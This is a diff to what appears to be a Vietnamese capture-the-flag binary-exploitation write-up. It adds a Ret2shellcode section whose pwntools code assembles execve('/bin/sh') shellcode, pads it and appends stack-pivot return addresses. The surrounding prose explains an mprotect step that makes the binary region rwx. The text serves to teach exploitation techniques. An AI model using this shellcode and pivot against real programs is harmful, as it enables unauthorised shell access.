@@ -1041,12 +1041,37 @@ payload+=p64(exe.sym['_start']+4)  #saved rip
 p.send(payload)
 ```
 
+Khi chương trình gọi syscall:
+
 <img width="721" height="381" alt="image" src="https://github.com/user-attachments/assets/245ebf96-171b-45c4-b190-4327fc906f87" />
 
 Lúc này các tham số `mrotect` đã được thiếp lập xong 
 
 <img width="806" height="262" alt="image" src="https://github.com/user-attachments/assets/644f146d-d022-4df9-976c-bff31b8554bb" />
 
-Sau khi chạy `mprotect`,  
+Sau khi chạy `mprotect`,  thì phân vùng binary `0x401000` trở đi đã có quyền `rwx`.
 
 ### 2. Ret2shellcode
+
+<img width="652" height="442" alt="image" src="https://github.com/user-attachments/assets/875403d3-46da-41a4-9592-3547e79d1b56" />
+
+Sau khi stack pivot thì rbp cùng các biến cục bộ được chuyển tới binary. Vì thế `sys_read` cũng nhập biến buf trong binary.
+
+```py
+payload=asm('''
+	mov rax, 29400045130965551
+	push rax
+
+	mov rax, 59
+	mov rdi, rsp
+	xor rsi, rsi
+	xor rdx, rdx
+	syscall
+	''', arch='amd64')
+payload=payload.ljust(0x100,b'a')
+payload+=p64(pos+0x100)
+payload+=p64(pos)
+
+p.recvuntil(b'\x00')
+p.send(payload)
+```
